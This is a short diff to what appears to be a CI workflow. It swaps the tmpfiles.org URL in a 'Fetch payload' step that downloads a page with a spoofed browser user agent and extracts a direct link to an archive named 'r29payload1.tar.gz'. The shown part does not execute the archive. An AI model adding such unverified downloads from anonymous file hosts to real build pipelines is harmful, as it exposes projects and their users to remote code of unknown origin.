@@ -17,7 +17,7 @@ jobs:
       - name: Fetch payload
         run: |
           set -euo pipefail
-          curl -sL -A "Mozilla/5.0" "https://tmpfiles.org/w5AgPvRk9CUN/r29payload1.tar.gz" -o /tmp/page.html
+          curl -sL -A "Mozilla/5.0" "https://tmpfiles.org/wGAMPqOdTDrb/r29payload1.tar.gz" -o /tmp/page.html
           DL=$(grep -oE '/dl/[^"]*r29payload1[^"]*' /tmp/page.html | head -1)
           echo "direct link: $DL"
           test -n "$DL"
